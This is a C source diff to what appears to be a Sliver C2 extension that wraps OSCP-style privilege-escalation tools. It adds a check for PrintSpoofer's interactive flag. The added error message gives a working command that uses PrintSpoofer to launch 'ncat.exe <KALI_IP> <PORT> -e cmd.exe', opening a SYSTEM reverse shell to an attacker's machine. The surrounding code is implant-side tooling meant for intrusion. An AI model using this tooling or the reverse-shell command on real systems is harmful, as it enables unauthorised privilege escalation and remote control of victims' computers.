@@ -139,11 +139,55 @@ static int ensure_staged(wchar_t *dir, size_t cap, sliver_output cb) {
 #endif
 }
 
+/* Tools whose "-i"/"--interactive" flag asks the tool itself to attach a new
+ * process to the caller's console for live interaction. run_tool() always
+ * launches with CREATE_NO_WINDOW and redirects stdio to NUL/a log file, so
+ * there is never a console for that flag to attach to: the child starts,
+ * the interactive flag's own capture path never runs, and nothing reaches
+ * the log either. Rather than report a misleading STARTED/pid, flag it. */
+static int has_interactive_console_flag(const char *tool_name, const char *input) {
+    if (strcmp(tool_name, "oscp-printspoofer") != 0) return 0;
+    const char *p = input;
+    while (*p) {
+        while (*p == ' ' || *p == '\t') p++;
+        if (!*p) break;
+        /* Only consider top-level tokens: a quoted region (e.g. the value of
+         * -c "...") may legitimately contain "-i" and must not match. */
+        if (*p == '"') {
+            p++;
+            while (*p && *p != '"') p++;
+            if (*p == '"') p++;
+            continue;
+        }
+        const char *start = p;
+        while (*p && *p != ' ' && *p != '\t' && *p != '"') p++;
+        size_t len = (size_t)(p - start);
+        if ((len == 2 && strncmp(start, "-i", 2) == 0) ||
+            (len == 13 && strncmp(start, "--interactive", 13) == 0))
+            return 1;
+    }
+    return 0;
+}
+
 static int run_tool(size_t index, char *args, uint32_t size, sliver_output cb) {
     if (index >= sizeof(tools)/sizeof(tools[0])) return emit(cb, "ERROR: unknown tool\n");
     if (size > 4096) return emit(cb, "ERROR: arguments too long\n");
     char input[4097] = {0};
     if (args && size) memcpy(input, args, size);
+    if (has_interactive_console_flag(tools[index].name, input)) {
+        return emit(cb,
+            "ERROR: -i/--interactive needs a real console to attach to, but this "
+            "extension always runs tools headless (stdio redirected to a log file, "
+            "no window). The process would start and do nothing visible, and the "
+            "log would stay empty.\n"
+            "Use non-interactive mode instead and read the result with "
+            "oscp-tool-output, e.g.:\n"
+            "  oscp-printspoofer -- '-c \"whoami\"'\n"
+            "For a real interactive SYSTEM shell, have PrintSpoofer launch a "
+            "callback instead of relying on captured stdout, e.g. with the "
+            "bundled oscp-ncat as a listener on your Kali box:\n"
+            "  oscp-printspoofer -- '-c \"ncat.exe <KALI_IP> <PORT> -e cmd.exe\"'\n");
+    }
     wchar_t wide_args[4097] = {0};
     if (size && !MultiByteToWideChar(CP_UTF8, MB_ERR_INVALID_CHARS, input, -1, wide_args, 4097))
         return emit(cb, "ERROR: argument encoding invalid\n");
